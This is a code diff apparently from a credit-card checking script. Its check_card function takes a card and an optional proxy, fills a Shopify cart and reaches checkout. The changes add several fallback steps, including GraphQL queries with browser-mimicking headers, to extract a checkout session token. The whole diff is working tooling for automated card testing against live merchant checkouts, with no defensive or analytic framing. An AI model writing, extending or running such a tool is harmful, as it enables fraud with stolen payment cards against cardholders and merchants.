@@ -158,7 +158,7 @@ async def check_card(cc, proxy_str=None):
             if r.status_code not in (200, 201):
                 return {"status": "ERROR", "message": f"Add to cart HTTP {r.status_code}: {r.text[:200]}"}
 
-            # ── Step 3: hit /checkout — Shopify SSR returns __remixContext ────
+            # ── Step 3: hit /checkout — follow redirects to final URL ──────────
             r = await s.get(
                 f"{SHOP_BASE}/checkout",
                 headers={
@@ -174,11 +174,12 @@ async def check_card(cc, proxy_str=None):
             curl_jar           = s.cookies
             html               = r.text
 
-            # Try extracting token from initial SSR HTML
+            # Try token from initial response
             session_token = extract_session_token(html)
 
-            # ── Step 4: if SSR didn't have it, hit the checkout URL directly ──
-            # Shopify sometimes needs a second GET to the full /checkouts/cn/... URL
+            # ── Step 4: hit the exact full URL Shopify landed on (with all params) ──
+            # auto_redirect=false&edge_redirect=true means Shopify served an edge
+            # bounce page — the NEXT request to that URL returns real SSR HTML
             if not session_token and "/checkouts/cn/" in checkout_url_final:
                 r2 = await s.get(
                     checkout_url_final,
@@ -191,41 +192,76 @@ async def check_card(cc, proxy_str=None):
                     },
                     allow_redirects=True,
                 )
+                checkout_url_final = str(r2.url)
+                curl_jar = s.cookies
                 session_token = extract_session_token(r2.text)
 
-            # ── Step 5: try the unstable/graphql session init endpoint directly ─
-            # Shopify's checkout JS calls this to get the session token on load
+            # ── Step 5: hit clean URL (no query params) — strips edge redirect flags ──
+            if not session_token and "/checkouts/cn/" in checkout_url_final:
+                clean_url = checkout_url_final.split("?")[0]
+                r3 = await s.get(
+                    clean_url,
+                    headers={
+                        **HEADERS_BASE,
+                        "Referer":        checkout_url_final,
+                        "Sec-Fetch-Dest": "document",
+                        "Sec-Fetch-Mode": "navigate",
+                        "Sec-Fetch-Site": "same-origin",
+                    },
+                    allow_redirects=True,
+                )
+                curl_jar = s.cookies
+                session_token = extract_session_token(r3.text)
+
+            # ── Step 6: GQL session query using checkout cookies ──────────────
             if not session_token:
-                checkout_token_path = extract_checkout_token(checkout_url_final) or ""
-                gql_init_body = {
-                    "query": """
-                        query SessionCreate {
-                          session {
-                            sessionToken
-                          }
-                        }
-                    """
-                }
+                for gql_query in [
+                    # Query 1: standard session query
+                    '{"query":"{ session { sessionToken } }"}',
+                    # Query 2: checkout session init that the JS normally fires
+                    '{"query":"query CheckoutSession { checkout { sessionToken } }"}',
+                ]:
+                    try:
+                        r_gql = await s.post(
+                            GQL_URL,
+                            content=gql_query,
+                            headers={
+                                **HEADERS_BASE,
+                                "Content-Type":               "application/json",
+                                "X-Shopify-Checkout-Version": "2025-03-18",
+                                "Origin":                     SHOP_BASE,
+                                "Referer":                    checkout_url_final,
+                                "Sec-Fetch-Dest":             "empty",
+                                "Sec-Fetch-Mode":             "cors",
+                                "Sec-Fetch-Site":             "same-origin",
+                            }
+                        )
+                        raw = r_gql.text
+                        m = re.search(r'"sessionToken"\s*:\s*"([^"]+)"', raw)
+                        if m:
+                            session_token = m.group(1)
+                            break
+                    except Exception:
+                        pass
+
+            # ── Step 7: hit /information page — Shopify old checkout fallback ──
+            if not session_token and "/checkouts/cn/" in checkout_url_final:
+                base = checkout_url_final.split("?")[0].rstrip("/")
+                info_url = f"{base}/information"
                 try:
-                    r3 = await s.post(
-                        GQL_URL,
-                        json=gql_init_body,
+                    r_info = await s.get(
+                        info_url,
                         headers={
                             **HEADERS_BASE,
-                            "Content-Type":               "application/json",
-                            "X-Shopify-Checkout-Version": "2025-03-18",
-                            "Origin":                     SHOP_BASE,
-                            "Referer":                    checkout_url_final,
-                            "Sec-Fetch-Dest":             "empty",
-                            "Sec-Fetch-Mode":             "cors",
-                            "Sec-Fetch-Site":             "same-origin",
-                        }
+                            "Referer":        checkout_url_final,
+                            "Sec-Fetch-Dest": "document",
+                            "Sec-Fetch-Mode": "navigate",
+                            "Sec-Fetch-Site": "same-origin",
+                        },
+                        allow_redirects=True,
                     )
-                    gql_data = r3.json()
-                    raw = json.dumps(gql_data)
-                    m = re.search(r'"sessionToken"\s*:\s*"([^"]+)"', raw)
-                    if m:
-                        session_token = m.group(1)
+                    curl_jar = s.cookies
+                    session_token = extract_session_token(r_info.text)
                 except Exception:
                     pass
 
